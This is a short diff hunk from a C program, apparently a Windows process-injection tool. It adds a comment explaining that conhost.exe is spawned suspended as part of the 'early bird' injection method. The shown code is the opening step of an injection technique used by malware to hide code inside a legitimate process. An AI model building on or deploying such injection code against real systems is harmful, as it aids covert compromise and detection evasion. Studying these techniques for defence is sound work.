@@ -55,6 +55,7 @@ int main(int argc, char* argv[]) {
     // Spawn conhost.exe & Inject
     char cmd[] = "C:\\Windows\\System32\\conhost.exe";
     
+    // CREATE_SUSPENDED is part of the 'early bird' injection method - we need to suspend a new process
     if (!CreateProcessA(NULL, cmd, NULL, NULL, FALSE, EXTENDED_STARTUPINFO_PRESENT | CREATE_SUSPENDED, NULL, NULL, &si.StartupInfo, &pi)) {
         printf("[!] CreateProcess failed: %d\n", GetLastError());
         return -1;
